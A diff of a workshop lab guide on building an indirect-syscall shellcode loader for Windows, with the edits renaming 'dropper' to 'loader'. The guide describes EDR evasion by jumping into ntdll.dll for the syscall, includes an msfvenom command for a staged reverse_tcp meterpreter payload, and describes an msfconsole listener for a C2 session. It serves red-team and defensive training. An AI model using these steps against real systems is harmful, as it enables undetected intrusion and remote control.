@@ -1,8 +1,8 @@
-## LAB Exercise 5: Indirect Syscall Dropper
-Related to the Win32 dropper, in this exercise we will make the third modification, creating the indirect syscall dropper. We will call this the indirect syscall dropper. 
+## LAB Exercise 5: Indirect Syscall Loader
+Related to the Win32-API loader, in this exercise we will make the third modification, creating the indirect syscall loader. We will call this the indirect syscall loader. 
 
-The main difference between the direct syscall dropper and the indirect syscall dropper is that **only part of the syscall stub** from a native function is **implemented directly** into the indirect syscall dropper itself. This means that we implement and execute ``mov r10, rcx``, ``mov eax, SSN`` and ``jmp qword ptr`` in the direct syscall dropper, but unlike the direct syscall dropper, we do not execute the syscall and return from the indirect syscall dropper's memory. Instead, we use ``jmp qword ptr`` to jump to the syscall address of the native function in ntdll.dll and **execute the syscall and return** from the **memory location of ntdll.dll**. Why this has an advantage over the direct syscall dropper is discussed in the next chapter, where we compare the direct syscall and indirect syscall techniques in the context of EDR evasion.
-That means, our goal is  and implement the required syscalls or syscall stubs from each of the four native functions directly into the assembly (dropper). 
+The main difference between the direct syscall loader and the indirect syscall loader is that **only part of the syscall stub** from a native function is **implemented directly** into the indirect syscall loader itself. This means that we implement and execute ``mov r10, rcx``, ``mov eax, SSN`` and ``jmp qword ptr`` in the direct syscall loader, but unlike the direct syscall loader, we do not execute the syscall and return from the indirect syscall loader's memory. Instead, we use ``jmp qword ptr`` to jump to the syscall address of the native function in ntdll.dll and **execute the syscall and return** from the **memory location of ntdll.dll**. Why this has an advantage over the direct syscall loader is discussed in the next chapter, where we compare the direct syscall and indirect syscall techniques in the context of EDR evasion.
+That means, our goal is  and implement the required syscalls or syscall stubs from each of the four native functions directly into the assembly (loader). 
 <details>
 
 ![01](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/a501db33-f6d4-429f-947f-4ceefeb91393)
@@ -10,20 +10,20 @@ That means, our goal is  and implement the required syscalls or syscall stubs fr
 </details>
 
 ## Exercise Tasks: 
-### Build Indirect Syscall Dropper
+### Build Indirect Syscall Loader
 | Task Nr.   | Task Description |
 | :---:      | ---              |
-| 1          | Download the indirect syscall dropper poc from the code section of this chapter.                 |
-| 2          | Most of the code is already implemented in the poc. However, you have to complete the indirect syscall dropper by performing the following tasks: <ul><li>Create a new header file ``syscalls.h`` and use the supplied code for syscalls.h, which follows in this playbook. Also include syscalls.h in the main code as header syscalls.h.</li><li>Import the ``syscalls.asm`` file as a resource and complete the assembly code by adding the missing assembler code for the remaining three native APIs following the scheme of the already implemented code for NtAllocateVirtualMemory. </li><li>Enable Microsoft Macro Assembler (MASM) in the direct syscall poc in Visual Studio.</li><li>Declare the three missing global variables to hold syscall instruction addresses</li></ul>                 |
+| 1          | Download the indirect syscall loader poc from the code section of this chapter.                 |
+| 2          | Most of the code is already implemented in the poc. However, you have to complete the indirect syscall loader by performing the following tasks: <ul><li>Create a new header file ``syscalls.h`` and use the supplied code for syscalls.h, which follows in this playbook. Also include syscalls.h in the main code as header syscalls.h.</li><li>Import the ``syscalls.asm`` file as a resource and complete the assembly code by adding the missing assembler code for the remaining three native APIs following the scheme of the already implemented code for NtAllocateVirtualMemory. </li><li>Enable Microsoft Macro Assembler (MASM) in the direct syscall poc in Visual Studio.</li><li>Declare the three missing global variables to hold syscall instruction addresses</li></ul>                 |
 | 3          | Create a staged x64 meterpreter shellcode with msfvenom, copy it to the poc and compile the poc.                |
 | 4          | Create and run a staged x64 meterpreter listener using msfconsole.                 |
 | 5          | Run your compiled .exe and check that a stable command and control channel opens.                 |
 
-### Analyse Indirect Syscall Dropper
+### Analyse Indirect Syscall Loader
 | Task Nr.   | Task Description |
 | :---:      | ---              |
-| 6          | Use the Visual Studio **dumpbin** tool to analyse the syscall dropper. Are any Win32 APIs being imported from kernel32.dll? Is the result what you expected?                   |
-| 7          | Use **x64dbg** to debug or analyse the dropper. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li> <li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected?</li></ul>                |
+| 6          | Use the Visual Studio **dumpbin** tool to analyse the syscall loader. Are any Win32 APIs being imported from kernel32.dll? Is the result what you expected?                   |
+| 7          | Use **x64dbg** to debug or analyse the loader. <ul><li>Check which Win32 APIs and native APIs are being imported. If they are being imported, from which module or memory location are they being imported? Is the result what you expected?</li> <li>Check from which module or memory location the syscalls for the four APIs used are being executed. Is the result what you expected?</li></ul>                |
 
 ## Visual Studio
 You can download the poc from the code section of this chapter. The code works as follows, shellcode declaration is done as before.
@@ -37,7 +37,7 @@ You can download the poc from the code section of this chapter. The code works a
 </details>
 
 ### Syscall and Return 
-As mentioned at the beginning of this chapter, we want to execute the ``syscall`` and ``return`` statements from the syscall stub of the native functions we are using from the memory of ntdll.dll. Therefore, we need to jump from the memory of the indirect dropper.exe to the syscall address of the corresponding native function in the memory of ntdll.dll at the right time This is done by executing ``jmp qword ptr`` in the indirect syscall dropper after ``mov r10, rcx`` and ``mov eax, SSN`` have been executed. To do this, we need to:
+As mentioned at the beginning of this chapter, we want to execute the ``syscall`` and ``return`` statements from the syscall stub of the native functions we are using from the memory of ntdll.dll. Therefore, we need to jump from the memory of the indirect loader.exe to the syscall address of the corresponding native function in the memory of ntdll.dll at the right time This is done by executing ``jmp qword ptr`` in the indirect syscall loader after ``mov r10, rcx`` and ``mov eax, SSN`` have been executed. To do this, we need to:
 
 - Open a handle to ntdll.dll at runtime using ``GetModuleHandleA``. 
 
@@ -163,7 +163,7 @@ UINT_PTR sysAddrNtWaitForSingleObject;
 
 
 
-The full **main code** of the **indirect syscall dropper** looks like this, and is already implemented in the poc from this chapter and can be downloaded. Again, we use the same native APIs to allocate memory, write memory, create a new thread and wait for exit.
+The full **main code** of the **indirect syscall loader** looks like this, and is already implemented in the poc from this chapter and can be downloaded. Again, we use the same native APIs to allocate memory, write memory, create a new thread and wait for exit.
 
 <details>
 <summary>Code</summary>
@@ -230,7 +230,7 @@ int main() {
 
     
 ### Header File
-Like the direct syscall dropper, we **no longer ask ntdll.dll** for the function definition of the native APIs we use. But we still want to use the native functions, so we need to define or **directly implement** the structure for all four native functions in a header file. In this case, the header file should be called **syscalls.h**. 
+Like the direct syscall loader, we **no longer ask ntdll.dll** for the function definition of the native APIs we use. But we still want to use the native functions, so we need to define or **directly implement** the structure for all four native functions in a header file. In this case, the header file should be called **syscalls.h**. 
 
 #### Task
 The **syscalls.h file does not currently exist** in the syscall poc folder, your **task** is to add a new header file named syscalls.h and implement the required code. The code for the syscalls.h file can be found in the code section below. You will also need to include the header ``syscalls.h`` in the main code. 
@@ -321,10 +321,10 @@ extern "C" {         // This is to ensure that the names of the functions are no
     
 
 ### Assembly Instructions
-As in the direct syscall dropper, we do not want to ask ntdll.dll for the syscall stub or the content or code of the syscall stub (assembly instructions ``mov r10, rcx``, ``mov eax, SSN`` etc.) of the native functions we use, instead we have to implement the necessary assembly code in the assembly itself. But compared to the direct syscall dropper, in the **indirect syscall dropper** we only implement a part of the syscall stub directly. That is, we implement ``mov r10, rcx``, ``mov eax, SSN``, but we replace the ``syscall`` instruction with ``jmp qword ptr``. This allows us to jump to the memory address of the syscall instruction in the memory of ntdll.dll, and the syscall- and return-instructions are executed in the memory of ntdll.dll. 
+As in the direct syscall loader, we do not want to ask ntdll.dll for the syscall stub or the content or code of the syscall stub (assembly instructions ``mov r10, rcx``, ``mov eax, SSN`` etc.) of the native functions we use, instead we have to implement the necessary assembly code in the assembly itself. But compared to the direct syscall loader, in the **indirect syscall loader** we only implement a part of the syscall stub directly. That is, we implement ``mov r10, rcx``, ``mov eax, SSN``, but we replace the ``syscall`` instruction with ``jmp qword ptr``. This allows us to jump to the memory address of the syscall instruction in the memory of ntdll.dll, and the syscall- and return-instructions are executed in the memory of ntdll.dll. 
      
      
-Also in this case, instead of using a tool to create the necessary assembly instructions, for the best learning experience we will **manually implement** the **assembly code** in our indirect syscall poc. To do this, you will find a file called ``syscalls.asm`` in the indirect syscall dropper poc directory, which contains some of the required assembler code. Compared to the direct syscall dropper poc, in the ``syscalls.asm`` file of the indirect syscall dropper poc, we need to be able to call the memory address of the respective syscall. This is necessary to realise the jmp in the memory of ntdll.dll. This is done with the following code for the syscall instructions of ``NtAllocateVirtualMemory``.
+Also in this case, instead of using a tool to create the necessary assembly instructions, for the best learning experience we will **manually implement** the **assembly code** in our indirect syscall poc. To do this, you will find a file called ``syscalls.asm`` in the indirect syscall loader poc directory, which contains some of the required assembler code. Compared to the direct syscall loader poc, in the ``syscalls.asm`` file of the indirect syscall loader poc, we need to be able to call the memory address of the respective syscall. This is necessary to realise the jmp in the memory of ntdll.dll. This is done with the following code for the syscall instructions of ``NtAllocateVirtualMemory``.
      
 The code below shows the assembler code for the syscall stub of ``NtAllocateVirtualMemory`` which is already implemented in the syscalls.asm file. 
 
@@ -350,9 +350,9 @@ END  ; End of the module
 </details>
      
 #### Task 
-It is **your task** to **add** the ``syscalls.asm`` file as a resource (existing item) to the indirect syscall dropper project and **complete the assembler code and C code** for the other three missing native APIs ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
+It is **your task** to **add** the ``syscalls.asm`` file as a resource (existing item) to the indirect syscall loader project and **complete the assembler code and C code** for the other three missing native APIs ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``.
 
-If you are unable to complete the assembly code at this time, you can use the assembly code from the solution and paste it into the ``syscalls.asm`` file in the **direct syscall dropper poc**. **Note** that the syscalls IDs are for **Windows 10 Enterprise 22H2** and may not work for your target. You may need to replace the syscalls IDs with the correct syscalls IDs for your target Windows version.
+If you are unable to complete the assembly code at this time, you can use the assembly code from the solution and paste it into the ``syscalls.asm`` file in the **direct syscall loader poc**. **Note** that the syscalls IDs are for **Windows 10 Enterprise 22H2** and may not work for your target. You may need to replace the syscalls IDs with the correct syscalls IDs for your target Windows version.
     
 <details>
     <summary>Solution</summary>
@@ -419,7 +419,7 @@ First, we need to **enable support** for **Microsoft Macro Assembler (MASM)** in
 </details>
 
 #### Task
-We also need to set the **item type** of the **syscalls.asm** file to Microsoft Macro Assembler, otherwise we will get an unresolved symbol error in the context of the native APIs used in the direct syscall dropper. We also set Excluded from Build to no and Content to yes. 
+We also need to set the **item type** of the **syscalls.asm** file to Microsoft Macro Assembler, otherwise we will get an unresolved symbol error in the context of the native APIs used in the direct syscall loader. We also set Excluded from Build to no and Content to yes. 
      
 <details>
 <summary>Solution</summary> 
@@ -444,7 +444,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=IPv4_Redirector_or_IPv4_Ka
 <img width="696" alt="11" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/8db4c57f-6f78-40d8-9775-e94082245c21">
 </p>
 
-The shellcode can then be copied into the direct syscall dropper poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.<p align="center">
+The shellcode can then be copied into the direct syscall loader poc by replacing the placeholder at the unsigned char, and the poc can be compiled as an x64 release.<p align="center">
 <img width="479" alt="12" src="https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/4399d98e-b1d8-44e8-b6e4-cf4fcfb37238">
 </p>
 </details>    
@@ -452,7 +452,7 @@ The shellcode can then be copied into the direct syscall dropper poc by replacin
 
 ## MSF-Listener
 #### Task
-Before we test the functionality of our direct syscall dropper, we need to create a listener within msfconsole.
+Before we test the functionality of our direct syscall loader, we need to create a listener within msfconsole.
 <details>
     
 **kali>**
@@ -473,7 +473,7 @@ run
 </details>
  
     
-Once the listener has been successfully started, you can run your compiled direct syscall dropper. If all goes well, you should see an incoming command and control session. 
+Once the listener has been successfully started, you can run your compiled direct syscall loader. If all goes well, you should see an incoming command and control session. 
 <details>
     
 <p align="center">
@@ -483,7 +483,7 @@ Once the listener has been successfully started, you can run your compiled direc
         
 
     
-## Dropper Analysis: Dumpbin
+## Loader Analysis: Dumpbin
 #### Task 
 The Visual Studio tool dumpbin can be used to check which Windows APIs are imported via ``kernel32.dll``. The following command can be used to check the imports. Which results do you expect?
 <details>    
@@ -506,10 +506,10 @@ dumpbin /imports Path/to/Direct_Syscall_Dropper.exe
 </details>   
     
     
-## Dropper Analysis: x64dbg
+## Loader Analysis: x64dbg
 #### Task 
-The first step is to run your direct syscall dropper, check that the .exe is running and that a stable meterpreter C2 channel is open. 
-Then we open x64dbg and attach to the running process, note that if you open the indirect syscall dropper directly in x64dbg, you need to run the assembly first.
+The first step is to run your direct syscall loader, check that the .exe is running and that a stable meterpreter C2 channel is open. 
+Then we open x64dbg and attach to the running process, note that if you open the indirect syscall loader directly in x64dbg, you need to run the assembly first.
      
 <details>
 <p align="center">
@@ -521,37 +521,37 @@ Then we open x64dbg and attach to the running process, note that if you open the
 </details>
      
 #### Task    
-Then we want to check which APIs (Win32 or Native) are being imported and from which module or memory location. Remember that in the indirect syscall dropper we no longer use Win32 APIs in the code and have implemented the structure for the native functions directly in the assembly. What results do you expect?
+Then we want to check which APIs (Win32 or Native) are being imported and from which module or memory location. Remember that in the indirect syscall loader we no longer use Win32 APIs in the code and have implemented the structure for the native functions directly in the assembly. What results do you expect?
      
 <details>
     <summary>Results</summary>
      
-Checking the imported symbols in our indirect syscall dropper, we should again see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are no longer imported by ``kernel32.dll``, or are no longer imported in general. So the result is the same as with dumpbin and seems to be valid. 
+Checking the imported symbols in our indirect syscall loader, we should again see that the Win32 APIs ``VirtualAlloc``, ``WriteProcessMemory``, ``CreateThread`` and ``WaitForSingleObject`` are no longer imported by ``kernel32.dll``, or are no longer imported in general. So the result is the same as with dumpbin and seems to be valid. 
      
 ![18](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/26e3f9eb-1d53-4e6d-aedd-44cd60a02f77)
      
-Also, looking at the imported symbols (symbols register), we see that instead of asking ntdll.dll for the code of the four required native functions ``NtAllocateVirutalMemory``, ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``, these native functions are implemented directly in the .text region of the dropper itself. 
+Also, looking at the imported symbols (symbols register), we see that instead of asking ntdll.dll for the code of the four required native functions ``NtAllocateVirutalMemory``, ``NtWriteVirtualMemory``, ``NtCreateThreadEx`` and ``NtWaitForSingleObject``, these native functions are implemented directly in the .text region of the loader itself. 
      
 ![19](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/36ea4a95-dc53-4562-80f8-55d692829276)  
      
-We use the "Follow in Disassembler" function to analyse the indirect syscall dropper to identify the lines of code where the calls to the native functions are made. 
+We use the "Follow in Disassembler" function to analyse the indirect syscall loader to identify the lines of code where the calls to the native functions are made. 
      
 ![20](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/6b8cfea2-63d0-4df1-8f31-898fa049b4ff)
 ![21](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/65708b83-bccd-4ac7-aeb8-c919a8c27c85)
      
-Furthermore, in the case of the indirect syscall dropper, we can identify the lines of code used to open a handle to ntdll.dll using ``GetModuleHandleA``, then get the start address of the native functions using ``GetProcAdress``, and finally calculate the address of the ``syscall`` instruction by adding 12bytes as an offset to the start address of the respective native function.
+Furthermore, in the case of the indirect syscall loader, we can identify the lines of code used to open a handle to ntdll.dll using ``GetModuleHandleA``, then get the start address of the native functions using ``GetProcAdress``, and finally calculate the address of the ``syscall`` instruction by adding 12bytes as an offset to the start address of the respective native function.
      
 ![22](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/2cac4810-3bcd-42ce-818b-fdf136799d8e)
      
 </details>
 
 #### Task
-Also in the case of the indirect syscall dropper we want to check in which module the syscall stub or the assembler instructions of the native functions are implemented and executed. Remember, unlike the direct syscall dropper from the previous chapter, in the indirect syscall dropper poc we have only implemented part of the syscall stub directly into the dropper itself. What results do you expect?
+Also in the case of the indirect syscall loader we want to check in which module the syscall stub or the assembler instructions of the native functions are implemented and executed. Remember, unlike the direct syscall loader from the previous chapter, in the indirect syscall loader poc we have only implemented part of the syscall stub directly into the loader itself. What results do you expect?
      
 <details>
     <summary>Results</summary>
      
-For example, in the context of the native function ``NtAllocateVirtualMemory``, we use the "Follow in Disassembler" function and should be able to see that the syscall stub is not fetched from ntdll.dll, but in the case of the indirect syscall dropper, only part of the assembly instructions are implemented directly into the .text section of the assembly. Furthermore, we can see that the jmp to the memory of ntdll.dll is done via ``jmp qword ptr`` and that the ``syscall`` statement and the ``return`` statement are executed from the memory location of ntdll.dll.  
+For example, in the context of the native function ``NtAllocateVirtualMemory``, we use the "Follow in Disassembler" function and should be able to see that the syscall stub is not fetched from ntdll.dll, but in the case of the indirect syscall loader, only part of the assembly instructions are implemented directly into the .text section of the assembly. Furthermore, we can see that the jmp to the memory of ntdll.dll is done via ``jmp qword ptr`` and that the ``syscall`` statement and the ``return`` statement are executed from the memory location of ntdll.dll.  
      
 ![23](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/8c329c7f-5298-438c-95c0-5fb458905092)
 ![24](https://github.com/VirtualAlllocEx/DEFCON-31-Syscalls-Workshop/assets/50073731/3067649a-52c9-4a67-b37e-89b4ccdfaed4)
@@ -563,9 +563,9 @@ For example, in the context of the native function ``NtAllocateVirtualMemory``, 
 
 ## Summary:
 - Made transition from direct syscalls to indirect syscalls
-- Dropper imports no longer Windows APIs from kernel32.dll
-- Dropper imports no longer Native APIs from ntdll.dll
-- Only a part of the syscall stub is directly implemented into .text section of the dropper itself
+- Loader imports no longer Windows APIs from kernel32.dll
+- Loader imports no longer Native APIs from ntdll.dll
+- Only a part of the syscall stub is directly implemented into .text section of the loader itself
 - The syscall- and return statement are executed from memory of ntdll.dll
 - User mode hooks in ntdll.dll and EDR can be bypassed 
 - EDR detection based on checking the return adress in the callstack can be bypassed.
